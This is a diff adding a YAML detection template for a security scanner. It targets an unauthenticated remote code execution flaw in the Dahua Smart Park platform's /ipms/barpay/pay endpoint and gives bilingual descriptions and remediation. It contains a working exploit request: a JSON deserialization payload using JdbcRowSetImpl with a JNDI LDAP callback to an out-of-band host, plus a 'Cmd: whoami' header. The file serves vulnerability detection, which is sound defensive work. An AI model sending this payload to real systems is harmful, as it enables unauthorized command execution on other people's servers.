@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0152
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /ipms/barpay/pay
+    Headers: |-
+      Cmd: whoami
+      Content-Type: application/json
+    PostData: '{"@type": "com.sun.rowset.JdbcRowSetImpl", "dataSourceName": "ldap://$oobDomain/A4", "autoCommit": true}'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    Logic: ""
+    OobWaitMs: 10000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华智慧园区综合管理平台ipms接口存在远程代码执行漏洞
+    Description: |-
+      大华智慧园区综合管理平台/ipms/barpay/pay存在远程代码执行漏洞，允许未经授权的攻击者执行系统命令。
+      【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+      【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+      【原语料域名】语料使用占位域名（已替换）
+    Solution: 禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+    AffectedProducts: 指纹：body="src=/WPMS/asset/common/js/jsencrypt.min.js"
+  en:
+    Name: Dahua Smart Park Integrated Management Platform ipms Endpoint Remote Code Execution Vulnerability
+    Description: |-
+      The /ipms/barpay/pay endpoint of the Dahua Smart Park Integrated Management Platform has a remote code execution vulnerability, allowing unauthorized attackers to execute system commands.
+      [Judgment basis (OOB callback)] The callback domain in the payload has been replaced with the engine variable `$oobDomain`; as long as the target actually makes an outbound connection, the callback platform will record a DNS hit — this is hard evidence that the code/command was actually executed, and no echo is needed.
+      [Prerequisites] A callback platform must be configured for the task; if it is not configured, `$oobDomain` is an empty string, the domain in the payload becomes an empty domain (harmless), and this template judges negative.
+      [Original corpus domain] The corpus used a placeholder domain (already replaced)
+    Solution: Do not hand untrusted input to code/command/expression execution (deserialization, OGNL/SpEL, JNDI, etc.); upgrade affected components; restrict server-initiated outbound connections on the egress side (which can significantly reduce the exploitability of such vulnerabilities).
+    AffectedProducts: 'Fingerprint: body="src=/WPMS/asset/common/js/jsencrypt.min.js"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
